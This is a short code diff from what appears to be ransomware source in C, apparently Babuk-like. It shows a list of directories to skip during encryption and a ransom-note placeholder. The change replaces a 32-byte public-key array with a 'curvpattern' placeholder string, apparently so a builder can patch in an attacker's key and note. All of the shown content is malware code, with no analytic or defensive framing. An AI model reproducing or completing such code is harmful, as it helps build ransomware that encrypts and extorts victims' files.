@@ -39,12 +39,7 @@ static const WCHAR* black[] = {
     L"Program Files", L"Program Files (x86)", L"#recycle", L"..", L"."
 };
 
-static BYTE m_publ[32] = {
-        'c',  'u',  'r',  'v',  'p',  'a',  't',  't',  'e',  'r',
-        'n',  0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-        0x00, 0x00
-};
+static BYTE m_publ[32] = "curvpatternxxxxxxxxxxxxxxxxxxxx";
 
 static const CHAR ransom_note[] =
 "notepatternxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx"
